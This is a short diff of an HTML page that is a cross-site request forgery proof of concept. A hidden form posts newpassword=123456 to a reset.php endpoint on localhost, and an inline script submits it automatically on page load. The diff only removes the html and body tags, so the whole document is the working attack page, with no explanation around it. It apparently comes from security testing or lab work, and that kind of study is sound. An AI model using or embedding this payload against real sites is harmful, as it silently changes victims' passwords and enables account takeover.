@@ -1,6 +1,5 @@
 
-<html>
-  <body>
+
 <form method="post"  action="http://localhost:80/reset.php">
 
 		 <input name="newpassword"  type="hidden" value="123456" />
@@ -10,5 +9,3 @@
 <script>
 	document.forms[0].submit();
 </script>	
- </body>
-</html>	
